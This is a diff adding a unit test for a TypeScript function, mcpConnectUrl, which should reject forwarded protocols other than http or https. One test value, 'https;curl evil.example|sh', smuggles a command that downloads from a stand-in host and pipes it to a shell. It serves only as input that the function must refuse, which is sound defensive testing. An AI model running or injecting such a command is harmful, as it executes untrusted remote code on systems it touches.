@@ -74,6 +74,14 @@ describe('mcpConnectUrl', () => {
     expect(mcpConnectUrl(request('evil.example with-space'))).toBeNull();
   });
 
+  it('refuses a protocol that is not http or https', () => {
+    const forwarded = (protocol: string) => ({ protocol, get: (_name: string) => 'memory.example.com' }) as never;
+    expect(mcpConnectUrl(forwarded('https'))).toBe('https://memory.example.com/v1/mcp');
+    expect(mcpConnectUrl(forwarded('https;curl evil.example|sh'))).toBeNull();
+    expect(mcpConnectUrl(forwarded('javascript'))).toBeNull();
+    expect(mcpConnectUrl(forwarded(''))).toBeNull();
+  });
+
   it('uses MEMINDEX_PUBLIC_URL over the Host header when it is set', () => {
     process.env.MEMINDEX_PUBLIC_URL = 'https://memory.example.com/';
     expect(mcpConnectUrl(request('evil.example with-space'))).toBe('https://memory.example.com/v1/mcp');
